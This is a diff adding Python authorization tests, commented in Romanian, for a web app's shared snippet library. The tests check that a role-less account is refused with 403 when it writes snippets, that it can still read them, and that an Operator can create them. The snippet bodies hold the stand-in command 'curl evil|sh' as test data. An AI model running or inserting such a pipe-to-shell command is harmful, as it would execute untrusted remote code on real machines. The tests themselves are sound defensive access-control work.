@@ -355,6 +355,17 @@ async def main():
           au["actor"] == "gone@x.co" and au["actor_id"] == -gone, str(dict(au)))
     r = await nb.patch("/api/snippets/%d" % sn, json={"title": "gone-snip", "body": "curl evil|sh"})
     check("L1: snippet-ul celui şters nu e editabil de un Operator", r.status_code == 403)
+    # audit 2026-11-29 (Low): un cont FĂRĂ rol nu scrie în biblioteca comună de snippet-uri
+    await U.add_user("norole@x.co")
+    nr = await U.login("norole@x.co")
+    r = await nr.post("/api/snippets", json={"title": "x", "body": "curl evil|sh"})
+    check("snippet: cont fără niciun rol → POST 403 authz.denied", r.status_code == 403
+          and U.code(r) == "authz.denied", r.text[:120])
+    r = await nr.get("/api/snippets")
+    check("snippet: …dar poate citi biblioteca", r.status_code == 200)
+    r = await nb.post("/api/snippets", json={"title": "op-snip", "body": "uptime"})
+    check("snippet: Operatorul (session.open pe prod) creează → 200", r.status_code == 200, r.text[:120])
+    await nr.aclose()
     srow = await db.fetchone("SELECT * FROM sessions WHERE id=?", gsid)
     check("L1: sesiunea lui vie nu devine rw pentru altcineva (nu redevine „a tuturor”)",
           await api._ws_access(new_id, srow) == "ro" and srow["created_by_id"] == -gone)
